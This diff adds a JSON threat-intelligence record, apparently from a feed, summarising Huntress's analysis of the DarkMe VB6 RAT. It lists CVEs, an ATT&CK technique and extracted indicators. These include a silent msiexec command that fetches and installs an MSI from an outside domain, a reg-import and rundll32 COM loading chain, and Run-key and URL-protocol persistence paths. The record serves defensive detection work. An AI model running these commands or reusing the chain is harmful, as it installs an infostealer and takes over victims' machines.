@@ -1,0 +1,100 @@
+{
+ "id": "2026-09-22-huntress-darkme-rat-a-vb6-apt-trojan-turned-conventional-infostealer",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "DarkMe RAT: A VB6 APT Trojan Turned Conventional Infostealer",
+ "url": "https://www.huntress.com/blog/darkme-rat-abandons-exploits",
+ "published": "2026-09-22",
+ "summary": "DarkMe, an APT-linked VB6 RAT known for using zero day exploits, turned up in two Huntress incidents stripped down to a plain .pif infostealer malware.",
+ "techniques": [
+  "T1547.001"
+ ],
+ "cves": [
+  "CVE-2023-38831",
+  "CVE-2024-21412"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "msiexec /i https://onlineview365.com/propi.msi /quiet /norestart",
+   "program": "msiexec.exe",
+   "section": "Staging: msiexec, an exemsi wrapper, and a script"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "EXPAND.EXE -R files.cab",
+   "program": "expand.exe",
+   "section": "Staging: msiexec, an exemsi wrapper, and a script"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%AppData%\\ComponentsFolder\\Coconout.dll",
+   "section": "Staging: msiexec, an exemsi wrapper, and a script"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c reg.exe import \"...filetext2.txt\" && rundll32.exe /sta {CFDC57BA-1705-45AF-BA10-EFC3D592982B}",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Staging: msiexec, an exemsi wrapper, and a script"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Classes\\CLSID\\{CFDC57BA-1705-45AF-BA10-EFC3D592982B}",
+   "section": "Staging: msiexec, an exemsi wrapper, and a script"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32 <dll>,<export>",
+   "program": "rundll32.exe",
+   "section": "The loader: Rundll32.exe and three Visual Basic 6 loaders"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe /sta {CLSID}",
+   "program": "rundll32.exe",
+   "section": "Stage 1: Coconout.dll, the COM entry point"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe /sta {CFDC57BA-...}",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "Stage 2: Use.dll, the gate and the persistence"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Classes\\Locked\\shell\\open\\command",
+   "section": "Persistence, written before the payload loads"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "Persistence, written before the payload loads"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "explorer.exe \"Locked://Newest\"",
+   "program": "explorer.exe",
+   "section": "Persistence, written before the payload loads"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%AppData%\\Microsoft\\clspack.exe",
+   "section": "Stage 3: Finalized.dll, profiling and RunPE"
+  }
+ ]
+}
